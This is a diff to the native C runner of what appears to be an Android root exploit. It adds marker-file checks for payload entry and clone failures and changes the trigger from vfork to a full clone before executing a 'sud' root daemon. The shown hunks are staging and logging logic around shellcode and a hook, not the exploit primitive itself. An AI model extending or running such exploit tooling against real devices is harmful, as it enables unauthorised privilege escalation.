@@ -799,8 +799,10 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         rc = 4;
         goto done;
     }
+    int early_payload = has_marker("/dev/dfP0");
     int early_df = has_marker("/dev/df");
     int early_hook = has_marker("/dev/dfH");
+    int early_clone_fail = has_marker("/dev/dfC1");
     int early_r0 = has_marker("/dev/dfr0");
     int early_r1 = has_marker("/dev/dfr1");
     int early_wb = has_marker("/dev/dfWB");
@@ -813,14 +815,18 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     if (early_r0) REPORTLN("pre-arm marker: df_self insmod exit 0");
     if (early_r1) REPORTLN("pre-arm marker: df_self insmod NONZERO");
     if (early_wb) REPORTLN("pre-arm marker: zram writeback closed");
+    if (early_payload) REPORTLN("pre-arm marker: payload entry exists");
+    if (early_clone_fail) REPORTLN("pre-arm marker: clone failure exists");
     if (early_daemon) REPORTLN("pre-arm marker: sud process marker exists");
     if (early_exec) REPORTLN("pre-arm marker: sud exec marker exists");
     if (early_exec_fail) REPORTLN("pre-arm marker: sud exec failure exists");
     if (early_rooted) REPORTLN("pre-arm marker: root identity marker exists");
-    REPORTLN("pre-arm markers: df=%d hook=%d r0=%d r1=%d wb=%d daemon=%d x0=%d e1=%d rooted=%d",
-             early_df, early_hook, early_r0, early_r1, early_wb, early_daemon,
+    REPORTLN("pre-arm markers: p0=%d df=%d hook=%d c1=%d r0=%d r1=%d wb=%d daemon=%d x0=%d e1=%d rooted=%d",
+             early_payload, early_df, early_hook, early_clone_fail,
+             early_r0, early_r1, early_wb, early_daemon,
              early_exec, early_exec_fail, early_rooted);
-    if (early_df || early_hook || early_r0 || early_r1 || early_wb || early_daemon
+    if (early_payload || early_df || early_hook || early_clone_fail
+            || early_r0 || early_r1 || early_wb || early_daemon
             || early_exec || early_exec_fail || early_rooted) {
         REPORTLN("***ABORT***: exploit markers appeared before hook arming");
         rc = 3;
@@ -841,8 +847,8 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     }
     /* Log before the checkpoint: reporting that exact phase releases the
      * Java property traffic and may fire the armed hook immediately. */
-    REPORTLN("* triggering vfork + exec sud route (df_self skipped)...");
-    REPORTLN("@phase native_sud_exec_trigger");
+    REPORTLN("* triggering full clone + exec sud route (df_self skipped)...");
+    REPORTLN("@phase native_fullclone_exec_trigger");
     createOrphanProcess(reporter);
 
     static const struct {
@@ -855,11 +861,13 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     } markers[] = {
         /* Check later-stage evidence first: a panic can arrive between two
          * polls. These markers come from this shellcode or the packaged sud. */
-        { "/dev/dfE1", "sud execve failed; inspecting dfws", "native_sud_exec_failed", 7, 3, 0 },
-        { "/dev/dfm0", "sud process started; socket and id still unproven", "native_sud_started", 6, -1, 0 },
-        { "/dev/dfX0", "sud child reached execve", "native_sud_exec", 3, -1, 0 },
-        { "/dev/dfH", "hook: fired fresh this run", "native_hook_fired", 2, -1, 0 },
-        { "/dev/df", "libc++: mutex acquired", "native_hook_mutex", 1, -1, 0 },
+        { "/dev/dfE1", "sud execve failed; inspecting dfws", "native_sud_exec_failed", 8, 3, 0 },
+        { "/dev/dfm0", "sud process started; socket and id still unproven", "native_sud_started", 7, -1, 0 },
+        { "/dev/dfC1", "full clone failed after all retries", "native_clone_failed", 5, 3, 0 },
+        { "/dev/dfX0", "sud child reached execve", "native_sud_exec", 4, -1, 0 },
+        { "/dev/dfH", "hook: fired fresh this run", "native_hook_fired", 3, -1, 0 },
+        { "/dev/df", "libc++: mutex acquired", "native_hook_mutex", 2, -1, 0 },
+        { "/dev/dfP0", "payload entered before uid/tid gate", "native_payload_entered", 1, -1, 0 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
     time_t t0 = time(NULL);
